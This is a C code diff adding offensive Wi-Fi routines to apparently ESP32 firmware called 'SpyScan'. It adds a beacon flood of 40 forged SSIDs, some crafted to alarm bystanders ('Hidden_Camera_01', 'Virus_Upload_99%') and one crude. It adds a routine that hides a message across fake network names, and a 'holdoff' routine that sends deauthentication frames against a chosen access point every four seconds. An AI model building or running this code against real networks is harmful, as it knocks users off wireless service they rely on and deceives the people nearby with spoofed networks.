@@ -256,6 +256,111 @@ static void beacon_run(uint16_t rounds) {
   s_state = ATK_IDLE;
 }
 
+static const char *const PARTY_SSIDS[40] = {
+    "FREE_BEER_HERE",     "YOUR_PHONE_IS_MINE", "SPYSCAN_WAS_HERE",
+    "fbi_van_2",          "NSA_MOBILE_NODE_7",  "PrettyFlyForAWiFi",
+    "WuTangLAN",          "BillWiTheScienceFi", "AbrahamLinksys",
+    "SilenceOfTheLANs",   "DropItLikeItsHotspot", "TellMyWiFiLoveHer",
+    "GetOffMyLAN",        "404_Network_Error",  "Loading...",
+    "Virus_Upload_99%",   "Free_V_Bucks_5G",    "Skynet_Global_Net",
+    "CIA_Field_Office",   "MI6_Safe_House",     "Hidden_Camera_01",
+    "Room_Bug_Active",    "Bluetooth_Is_Dead",  "SubGHz_Jammed",
+    "No_Internet_4_U",    "Router_I_HardlyKnow", "LAN_Solo",
+    "Panic_At_The_Cisco", "ByteMe_5GHz",        "Ping_Pong_AP",
+    "MartinRouterKing",   "ItHurtsWhenIP",      "ThePromisedLAN",
+    "WinternetIsComing",  "NotTheWiFiURlooking", "YellPenisForPass",
+    "Police_Drone_4",     "AirTag_Relay_99",    "RF_Sweeper_Online",
+    "SpyScan_V2_SPICY",
+};
+
+void off_party(uint16_t rounds) {
+  if (!rounds) rounds = 1;
+  if (rounds > 100) rounds = 100;
+  if (s_state != ATK_IDLE) {
+    sc_out("I,%lu,party_deferred,attack_active\n", (unsigned long)now_ms());
+    return;
+  }
+  uint8_t f[160];
+  s_state = ATK_BEACON;
+  off_hop_hold(true);
+  for (uint16_t r = 0; r < rounds; r++) {
+    for (size_t k = 0; k < 40; k++) {
+      uint8_t bssid[6] = {0x02, 0x50, 0x41, (uint8_t)k,
+                          (uint8_t)(esp_random() & 0xFF),
+                          (uint8_t)(esp_random() & 0xFF)};
+      uint16_t n = build_beacon(f, bssid, (const uint8_t *)PARTY_SSIDS[k],
+                                (uint8_t)strlen(PARTY_SSIDS[k]), 6);
+      esp_wifi_80211_tx(WIFI_IF_STA, f, n, false);
+      vTaskDelay(pdMS_TO_TICKS(4));
+    }
+  }
+  sc_out("X,%lu,party,%u,40,done\n", (unsigned long)now_ms(), rounds);
+  off_hop_hold(false);
+  s_state = ATK_IDLE;
+}
+
+void off_steg_ssid(const char *msg, uint16_t rounds) {
+  if (!msg || !msg[0]) msg = "SPYSCAN";
+  if (!rounds) rounds = 2;
+  if (rounds > 50) rounds = 50;
+  if (s_state != ATK_IDLE) {
+    sc_out("I,%lu,steg_deferred,attack_active\n", (unsigned long)now_ms());
+    return;
+  }
+  size_t len = strlen(msg);
+  if (len > 16) len = 16;
+  uint8_t f[160];
+  s_state = ATK_BEACON;
+  off_hop_hold(true);
+  for (uint16_t r = 0; r < rounds; r++) {
+    for (size_t k = 0; k < len; k++) {
+      char ssid[16];
+      int slen = snprintf(ssid, sizeof(ssid), "%02u_%c",
+                          (unsigned)(k + 1), msg[k]);
+      uint8_t bssid[6] = {0x02, 0x53, 0x54, (uint8_t)(k + 1),
+                          (uint8_t)(esp_random() & 0xFF),
+                          (uint8_t)(esp_random() & 0xFF)};
+      uint16_t n = build_beacon(f, bssid, (const uint8_t *)ssid,
+                                (uint8_t)slen, 6);
+      esp_wifi_80211_tx(WIFI_IF_STA, f, n, false);
+      vTaskDelay(pdMS_TO_TICKS(4));
+    }
+  }
+  sc_out("X,%lu,steg,%u,done\n", (unsigned long)now_ms(), (unsigned)len);
+  off_hop_hold(false);
+  s_state = ATK_IDLE;
+}
+
+static bool s_holdoff_on = false;
+static uint8_t s_holdoff_bssid[6];
+static uint32_t s_holdoff_next = 0;
+static uint32_t s_holdoff_count = 0;
+
+void off_holdoff_start(const uint8_t *bssid) {
+  if (!bssid) return;
+  memcpy(s_holdoff_bssid, bssid, 6);
+  s_holdoff_on = true;
+  s_holdoff_count = 0;
+  s_holdoff_next = 0; /* fire immediately */
+  sc_out("I,%lu,holdoff,on\n", (unsigned long)now_ms());
+}
+
+void off_holdoff_stop(void) {
+  s_holdoff_on = false;
+  sc_out("I,%lu,holdoff,off\n", (unsigned long)now_ms());
+}
+
+void off_holdoff_tick(uint32_t t) {
+  if (!s_holdoff_on) return;
+  if ((int32_t)(t - s_holdoff_next) >= 0) {
+    off_kick(s_holdoff_bssid, NULL, 8, 0x07);
+    s_holdoff_count++;
+    s_holdoff_next = t + 4000;
+    sc_out("X,%lu,holdoff,kick,%lu\n", (unsigned long)t,
+           (unsigned long)s_holdoff_count);
+  }
+}
+
 void off_beacon(uint16_t rounds) {
   if (!rounds)
     rounds = 1;
